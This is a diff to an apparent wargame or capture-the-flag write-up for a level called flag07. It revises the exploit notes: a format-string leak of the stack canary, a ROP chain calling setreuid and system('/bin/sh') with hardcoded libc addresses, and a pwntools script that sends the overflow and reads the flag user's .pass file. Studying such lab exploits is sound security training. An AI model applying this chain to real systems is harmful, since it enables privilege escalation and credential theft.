@@ -53,7 +53,7 @@ setreuid(1024, 1024) ; system("/bin/sh")
 payload = "A"*72 + p64(canary) + "B"*8 + ROP_CHAIN
 ROP = [align ret]*n + pop_rdi;1024; pop_rsi;1024; setreuid; pop_rdi;&"/bin/sh"; system
 ```
-Addresses resolved dynamically: symbols via `nm -D` (setreuid=`0x127330`, system=`0x058750`), `/bin/sh` via string search, gadgets via **executable-segment byte search**.
+Addresses **hardcoded** (ASLR off, same libc as level03–10): `pop rdi`=`0x7ffff7d0f84b`, `pop rsi`=`0x7ffff7d10b3d`, `setreuid`=`0x7ffff7d27330`, `system`=`0x7ffff7c58750`, `/bin/sh`=`0x7ffff7dcc42f`. (Originally found via `nm -D` + executable-segment byte search — see ① below.)
 
 ---
 
@@ -80,10 +80,16 @@ ALIGNS = [1, 0, 2]   # try alignment-ret counts in order; accept when ===DONE===
 # actual success: 0  (no alignment ret needed)
 ```
 
-### ③ Delivery — PIPE + staged sending
-- **Use PIPE** (not PTY): a tty drops bytes when its buffer fills → corrupts the 256B overflow.
-- **Header first, body (256B) separately**: sending at once lets stdio read-ahead swallow the shell commands too.
-- Send shell commands repeatedly after a short delay.
+### ③ Delivery — pwntools + SSH, single-shot
+```python
+io.recvuntil(b'Route tag:');  io.sendline(b'%23$p')            # leak canary
+io.recvuntil(b'Routing via'); canary = int(re.search(rb'0x[0-9a-fA-F]+', io.recvline()).group(), 16)
+io.recvuntil(b'Header');      io.sendline(b'deadbeef %04x 0000' % 0x100)   # word1=256, word2=0
+io.recvuntil(b'Transmit');    io.send((b'A'*72 + p64(canary) + b'B'*8 + rop).ljust(0x100, b'C'))
+io.sendline(b'cat /home/flag07/.pass; exit')
+```
+- `recvuntil` on each prompt keeps the protocol stages in sync (no PTY/stdio read-ahead issues).
+- The body must be sent **after** the `Transmit` prompt so `fread` reads exactly it.
 
 ---
 
